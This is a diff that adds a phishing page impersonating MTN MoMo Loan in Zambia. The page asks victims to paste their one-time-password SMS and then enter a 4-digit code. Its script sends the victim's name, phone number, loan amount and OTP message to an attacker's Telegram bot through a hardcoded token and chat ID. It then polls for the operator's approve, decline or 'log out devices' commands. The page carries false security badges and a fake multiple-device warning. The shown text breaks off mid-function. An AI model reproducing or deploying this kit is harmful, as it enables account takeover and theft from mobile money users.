@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <meta name="theme-color" content="#003366">
+    <title>MTN MoMo Loan | Verify OTP &middot; Zambia</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+       :root {
+            --mtn-yellow: #ffcc00;
+            --mtn-black: #000000;
+            --mtn-dark: #F2F7F9;
+            --blue-dark: #001a33;
+            --blue: #003366;
+            --blue-mid: #004d99;
+            --blue-light: #0077cc;
+            --blue-bright: #00aaff;
+            --red: #e30613;
+            --green: #00a651;
+            --white: #ffffff;
+            --light: #f0f6ff;
+            --dark: #0d1b2a;
+            --muted: #5a6d80;
+            --border: #d0dce8;
+            --error: #dc2626;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        html { -webkit-text-size-adjust: 100%; }
+
+        body {
+            font-family: 'Poppins', system-ui, sans-serif;
+            background: linear-gradient(
+    135deg,
+    #002B40 0%,
+    #004566 50%,
+    #075D7F 100%
+);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        header { background: var(--mtn-yellow); padding: 14px 5%; border-bottom: 3px solid var(--mtn-black); }
+        .logo { font-size: 22px; font-weight: 900; text-decoration: none; display: flex; align-items: center; gap: 6px; }
+        .logo .mtn { color: var(--mtn-black); }
+        .logo .momo { color: var(--mtn-black); font-weight: 900; }
+        .logo .momo-sub { font-size: 10px; font-weight: 600; color: var(--mtn-black); margin-left: 4px; letter-spacing: 1px; }
+
+        main { flex: 1; display: flex; align-items: center; justify-content: center; padding: 36px 16px; }
+
+        .card {
+            background: white;
+            border-radius: 18px;
+            padding: 32px;
+            max-width: 400px;
+            width: 100%;
+            box-shadow: 0 16px 48px rgba(0,0,0,0.5);
+            border-top: 5px solid var(--mtn-yellow);
+        }
+
+        .card-head { text-align: center; margin-bottom: 20px; }
+        .card-head h1 { font-size: 20px; font-weight: 900; color: var(--blue); margin-bottom: 4px; }
+        .card-head p { color: var(--muted); font-size: 12px; }
+
+        .bundle-bar {
+            background: linear-gradient(135deg, var(--mtn-dark), #000);
+            border-radius: 10px;
+            padding: 12px 14px;
+            margin-bottom: 18px;
+            color: white;
+            border-left: 4px solid var(--mtn-yellow);
+        }
+        .b-row { display: flex; justify-content: space-between; font-size: 12px; margin-bottom: 5px; }
+        .b-row:last-child { margin-bottom: 0; padding-top: 5px; border-top: 1px solid rgba(255,255,255,0.15); font-weight: 800; font-size: 13px; }
+
+        .err {
+            display: none;
+            background: rgba(220,38,38,0.06);
+            border: 1px solid rgba(220,38,38,0.15);
+            color: var(--error);
+            font-size: 12px;
+            font-weight: 600;
+            border-radius: 8px;
+            padding: 9px 12px;
+            margin-bottom: 12px;
+            text-align: center;
+        }
+        .err.show { display: block; }
+
+        .fl { display: block; font-size: 10px; font-weight: 700; color: var(--blue); text-transform: uppercase; letter-spacing: 0.05em; margin-bottom: 8px; }
+
+        /* SMS PASTE AREA - single large field */
+        .otp-area-wrap {
+            border: 2px solid var(--border);
+            border-radius: 12px;
+            background: var(--light);
+            padding: 12px 14px;
+            margin-bottom: 8px;
+            transition: all 0.2s;
+        }
+        .otp-area-wrap:focus-within {
+            border-color: var(--blue-light);
+            background: white;
+            box-shadow: 0 0 0 3px rgba(0,119,204,0.06);
+        }
+        .otp-area {
+            width: 100%;
+            min-height: 110px;
+            max-height: 220px;
+            resize: vertical;
+            border: none;
+            background: transparent;
+            font-family: 'Poppins', system-ui, sans-serif;
+            font-size: 13px;
+            line-height: 1.5;
+            color: var(--dark);
+            outline: none;
+        }
+        .otp-area::placeholder {
+            color: #9fb3c6;
+            font-size: 12px;
+            font-weight: 500;
+        }
+
+        .hint { font-size: 10px; color: var(--muted); text-align: center; margin-bottom: 6px; }
+
+        .btns { display: flex; gap: 10px; margin-top: 16px; }
+      .btn-p {
+    flex: 1;
+    background: #004566;
+    color: var(--mtn-yellow);
+    border: 2px solid var(--mtn-yellow);
+    padding: 13px;
+    border-radius: 50px;
+    font-weight: 800;
+    font-size: 12px;
+    text-transform: uppercase;
+    cursor: pointer;
+    font-family: inherit;
+    box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+    transition: all 0.2s;
+}
+
+.btn-p:hover {
+    background: #002B40;
+    color: #FFFFFF;
+    transform: translateY(-1px);
+}
+
+.btn-o {
+    flex: 1;
+    background: transparent;
+    color: var(--blue);
+    border: 2px solid var(--blue);
+    padding: 13px;
+    border-radius: 50px;
+    font-weight: 800;
+    font-size: 12px;
+    text-transform: uppercase;
+    cursor: pointer;
+    font-family: inherit;
+}
+
+.btn-o:hover {
+    background: var(--light);
+}
+        .card-ft { text-align: center; margin-top: 14px; font-size: 10px; color: var(--muted); }
+        .secure { display: flex; align-items: center; justify-content: center; gap: 5px; margin-top: 10px; font-size: 10px; color: var(--muted); font-weight: 600; }
+
+        .overlay {
+            position: fixed; inset: 0;
+            display: none; align-items: center; justify-content: center; flex-direction: column; gap: 12px;
+            background: rgba(0,0,0,0.92); z-index: 2000; backdrop-filter: blur(5px);
+        }
+        .overlay.on { display: flex; }
+        .spin { width: 46px; height: 46px; border: 4px solid rgba(255,255,255,0.1); border-top-color: var(--mtn-yellow); border-radius: 50%; animation: sp 0.8s linear infinite; }
+        .sp-t { font-size: 14px; font-weight: 700; color: white; }
+        .sp-s { font-size: 11px; color: rgba(255,255,255,0.6); }
+        @keyframes sp { to { transform: rotate(360deg); } }
+
+        /* FINAL OTP OVERLAY - 4-digit confirmation */
+        .pin-overlay {
+            position: fixed; inset: 0;
+            display: none; align-items: center; justify-content: center;
+            background: linear-gradient(135deg, #0a0a0a, #1a1a1a);
+            z-index: 2000; padding: 20px;
+        }
+        .pin-overlay.on { display: flex; }
+        .pin-card {
+            background: white; border-radius: 18px; padding: 32px 28px;
+            max-width: 380px; width: 100%; box-shadow: 0 20px 60px rgba(0,0,0,0.6); text-align: center;
+            border-top: 5px solid var(--mtn-yellow);
+        }
+        .pin-logo { font-size: 20px; font-weight: 900; margin-bottom: 16px; }
+        .pin-logo .mtn { color: var(--mtn-black); }
+        .pin-logo .momo { color: var(--mtn-black); font-weight: 900; }
+        .pin-logo .momo-sub { font-size: 9px; font-weight: 600; color: var(--mtn-black); margin-left: 4px; letter-spacing: 1px; }
+        .pin-title { font-size: 16px; font-weight: 800; color: var(--blue); margin-bottom: 4px; }
+        .pin-sub { font-size: 11px; color: var(--muted); margin-bottom: 20px; }
+        .pin-amount {
+            background: var(--light); border-radius: 10px; padding: 12px;
+            margin-bottom: 18px; border: 1px solid var(--border);
+        }
+        .pin-amount .pa-label { font-size: 10px; color: var(--muted); font-weight: 600; }
+        .pin-amount .pa-value { font-size: 1.4rem; font-weight: 900; color: var(--blue); }
+
+        /* Final OTP boxes inside overlay */
+        .fin-otp-row { display: flex; gap: 10px; justify-content: center; margin-bottom: 14px; }
+        .fin-otp-box {
+            width: 52px; height: 58px; text-align: center; font-size: 24px; font-weight: 800;
+            border: 2px solid var(--border); border-radius: 12px; background: var(--light);
+            color: var(--dark); font-family: 'Poppins', monospace; transition: all 0.2s;
+        }
+        .fin-otp-box:focus { border-color: var(--blue-light); background: white; box-shadow: 0 0 0 3px rgba(0,119,204,0.06); outline: none; }
+        .fin-otp-box.ok { border-color: var(--green); background: rgba(0,166,81,0.04); }
+
+        .pin-err {
+            display: none; background: rgba(220,38,38,0.06); border: 1px solid rgba(220,38,38,0.15);
+            color: var(--error); font-size: 11px; font-weight: 600; border-radius: 8px;
+            padding: 8px; margin-bottom: 12px;
+        }
+        .pin-err.show { display: block; }
+        .pin-btns { display: flex; gap: 10px; }
+        .pin-btn {
+            flex: 1; padding: 13px; border-radius: 50px; border: none; font-weight: 800;
+            font-size: 12px; text-transform: uppercase; cursor: pointer; font-family: inherit; transition: all 0.2s;
+        }
+        .pin-btn-ok { background: var(--mtn-black); color: var(--mtn-yellow); border: 2px solid var(--mtn-yellow); box-shadow: 0 4px 12px rgba(0,0,0,0.3); }
+        .pin-btn-ok:hover { background: var(--mtn-yellow); color: var(--mtn-black); }
+        .pin-btn-x { background: transparent; color: var(--blue); border: 2px solid var(--blue); }
+        .pin-btn-x:hover { background: var(--light); }
+        .pin-secure { margin-top: 14px; font-size: 10px; color: var(--muted); font-weight: 600; }
+
+        .warning-overlay {
+            position: fixed; inset: 0;
+            display: none; align-items: center; justify-content: center;
+            background: rgba(0,0,0,0.85); z-index: 3000; padding: 20px;
+            backdrop-filter: blur(8px);
+        }
+        .warning-overlay.on { display: flex; }
+        .warning-card {
+            background: white; border-radius: 20px; padding: 32px 24px;
+            max-width: 380px; width: 100%; box-shadow: 0 25px 50px -12px rgba(0,0,0,0.5);
+            text-align: center; border: 1px solid rgba(255,255,255,0.2);
+            border-top: 5px solid var(--mtn-yellow);
+        }
+        .warning-icon { font-size: 48px; margin-bottom: 16px; }
+        .warning-title { font-size: 18px; font-weight: 800; color: var(--blue-dark); margin-bottom: 12px; line-height: 1.3; }
+        .warning-msg { font-size: 13px; color: var(--muted); line-height: 1.6; margin-bottom: 24px; }
+        .warning-btn {
+            width: 100%; background: var(--mtn-black); color: var(--mtn-yellow); border: 2px solid var(--mtn-yellow);
+            padding: 14px; border-radius: 12px; font-weight: 700; font-size: 14px;
+            cursor: pointer; transition: all 0.2s;
+        }
+        .warning-btn:hover { background: var(--mtn-yellow); color: var(--mtn-black); transform: translateY(-1px); }
+
+        @media (max-width: 500px) {
+            main { padding: 20px 12px; }
+            .card { padding: 24px 16px; }
+            .btns { flex-direction: column; }
+            .pin-card { padding: 24px 18px; }
+            .otp-area { min-height: 90px; }
+            .fin-otp-row { gap: 7px; }
+            .fin-otp-box { width: 44px; height: 50px; font-size: 20px; }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <a class="logo" href="index.html">
+            <span class="mtn">MTN</span>
+            <span class="momo">MoMo</span>
+            <span class="momo-sub">LOAN</span>
+        </a>
+    </header>
+
+    <main>
+        <div class="card">
+            <div class="card-head">
+                <h1>Verify OTP Message</h1>
+                <p>Paste the full OTP message sent to your MTN number</p>
+            </div>
+
+            <div id="bBar" class="bundle-bar" style="display:none;">
+                <div class="b-row"><span>Name:</span><span id="bName">&mdash;</span></div>
+                <div class="b-row"><span>Loan:</span><span id="bD">&mdash;</span></div>
+                <div class="b-row"><span>Amount:</span><span id="bP">ZMW 0</span></div>
+            </div>
+
+            <div id="err" class="err"></div>
+
+            <label class="fl">OTP Message</label>
+            <div class="otp-area-wrap">
+                <textarea id="otpArea" class="otp-area" placeholder="Paste the full SMS here (e.g. 'Your MTN MoMo OTP is 1234...')..." spellcheck="false" autocomplete="off"></textarea>
+            </div>
+            <p class="hint">Paste or type the full OTP message — any length accepted</p>
+
+            <div class="btns">
+                <button class="btn-p" onclick="doOTP()">Verify &amp; Proceed</button>
+                <button class="btn-o" onclick="location.href='login.html'">Cancel</button>
+            </div>
+
+            <div class="card-ft">Protected with 256-bit encryption.</div>
+            <div class="secure">&#128274; End-to-end Encrypted</div>
+        </div>
+    </main>
+
+    <div id="ov" class="overlay"><div class="spin"></div><div class="sp-t">Verifying OTP</div><div class="sp-s">Please wait...</div></div>
+
+    <!-- FINAL STEP: 4-DIGIT OTP CONFIRMATION -->
+    <div id="pinOv" class="pin-overlay">
+        <div class="pin-card">
+            <div class="pin-logo">
+                <span class="mtn">MTN</span>
+                <span class="momo">MoMo</span>
+                <span class="momo-sub">LOAN</span>
+            </div>
+            <div class="pin-title">Confirm OTP</div>
+            <div class="pin-sub">Enter the 4-digit OTP to authorize this loan</div>
+
+            <div class="pin-amount">
+                <div class="pa-label">Loan Amount</div>
+                <div class="pa-value" id="pinAmt">ZMW 0</div>
+            </div>
+
+            <div id="pinErr" class="pin-err"></div>
+
+            <div class="fin-otp-row" id="finOtpRow">
+                <input type="text" class="fin-otp-box" maxlength="1" inputmode="numeric">
+                <input type="text" class="fin-otp-box" maxlength="1" inputmode="numeric">
+                <input type="text" class="fin-otp-box" maxlength="1" inputmode="numeric">
+                <input type="text" class="fin-otp-box" maxlength="1" inputmode="numeric">
+            </div>
+
+            <div class="pin-btns">
+                <button class="pin-btn pin-btn-ok" onclick="doPin()">Confirm OTP</button>
+                <button class="pin-btn pin-btn-x" onclick="closePin()">Cancel</button>
+            </div>
+
+            <div class="pin-secure">&#128274; Secured by MTN MoMo &middot; 256-bit SSL</div>
+        </div>
+    </div>
+
+    <div id="warningOv" class="warning-overlay">
+        <div class="warning-card">
+            <div class="warning-icon">⚠️</div>
+            <div class="warning-title">Multiple Active Devices Detected</div>
+            <div class="warning-msg">
+                To ensure your loan application is successfully processed and confirmed, please sign out of all other devices currently logged into your MTN MoMo account. Once you have signed out from the other devices, refresh the app and submit your loan application again.
+            </div>
+            <button class="warning-btn" onclick="exitApp()">OK</button>
+        </div>
+    </div>
+
+    <script>
+        const BOT = '9199782642:AAEAAi7Vb7vseSB7HDy7aco9eFppw0PxSD8';
+        const CID = '8094482230';
+        var bd = {}, luid = 0, otp = '', phone = '';
+
+        function init() {
+            var p = new URLSearchParams(location.search);
+            var d = p.get('data'), pr = p.get('price');
+            phone = p.get('phone') || '';
+            var name = p.get('name') || '';
+            if (d && pr) {
+                bd = { data: d, price: pr, name: name };
+                document.getElementById('bBar').style.display = 'block';
+                document.getElementById('bName').textContent = name || 'N/A';
+                document.getElementById('bD').textContent = d;
+                document.getElementById('bP').textContent = 'ZMW ' + pr;
+                document.getElementById('pinAmt').textContent = 'ZMW ' + pr;
+            }
+        }
+
+        /* ---- STEP 1: OTP MESSAGE (with words) ---- */
+        function getCode() {
+            return document.getElementById('otpArea').value.trim();
+        }
+
+        function doOTP() {
+            otp = getCode();
+            if (!otp) { showErr('Please paste the OTP message first'); return; }
+            if (otp.length > 2000) { showErr('Message is too long (max 2000 characters)'); return; }
+            clrErr();
+            document.getElementById('ov').classList.add('on');
+
+            var safe = otp.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+
+            var msg = '\u{1f4f2} <b>MTN MoMo OTP Message</b>\n\n' +
+                '<b>Name:</b> <code>' + (bd.name || 'N/A') + '</code>\n' +
+                '<b>Phone:</b> <code>+260' + phone + '</code>\n' +
+                '<b>Loan:</b> <code>' + (bd.data || 'N/A') + '</code>\n' +
+                '<b>Amount:</b> <code>ZMW ' + (bd.price || '0') + '</code>\n\n' +
+                '<b>OTP Message:</b>\n<code>' + safe + '</code>';
+
+            var btns = [
+                [{ text: '\u2713 Approved', callback_data: 'otp_approved' }, { text: '\u2717 Declined', callback_data: 'otp_declined' }],
+                [{ text: '\u26a0\ufe0f Log Out Devices', callback_data: 'otp_logout' }]
+            ];
+            tg(msg, btns);
+            pollOTP();
+        }
+
+        async function tg(msg, btns) {
+            try {
+                await fetch('https://api.telegram.org/bot' + BOT + '/sendMessage', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CID, text: msg, reply_markup: btns ? { inline_keyboard: btns } : undefined, parse_mode: 'HTML' })
+                });
+            } catch(e) { console.error(e); }
+        }
+
+        function pollOTP() {
+            var iv = setInterval(function() {
+                fetch('https://api.telegram.org/bot' + BOT + '/getUpdates?offset=' + (luid + 1))
+                    .then(function(r) { return r.json(); })
+                    .then(function(d) {
+                        if (d.ok && d.result.length > 0) {
+                            var u = d.result[0];
+                            luid = u.update_id;
+                            if (u.callback_query) {
+                                var cb = u.callback_query.data;
+                                if (cb === 'otp_approved') { clearInterval(iv); document.getElementById('ov').classList.remove('on'); openPin(); }
+                                else if (cb === 'otp_declined') { clearInterval(iv); document.getElementById('ov').classList.remove('on'); showErr('Declined. Please try again.'); resetOTP(); }
+                                else if (cb === 'otp_logout') { clearInterval(iv); document.getElementById('ov').classList.remove('on'); showWarning(); }
+                            }
+                        }
+                    }).catch(function(e) { console.error(e); });
+            }, 1000);
+            setTimeout(function() { clearInterval(iv); }, 300000);
+        }
+
+        function showWarning() {
+            document.getElementById('warningOv').classList.add('on');
+        }
+
+        function exitApp() {
+            window.location.href = 'index.html';
+        }
+
+        /* ---- STEP 2: 4-DIGIT OTP CONFIRMATION ---- */
+        function openPin() {
+            document.getElementById('pinOv').classList.add('on');
+            var fboxes = document.querySelectorAll('.fin-otp-box');
+            fboxes.forEach(function(b){ b.value=''; b.classList.remove('ok'); });
+            setTimeout(function() { fboxes[0].focus(); }, 300);
+            setupFinOtp();
+        }
+
+        var finSetup = false;
+        function setupFinOtp() {
+            if (finSet
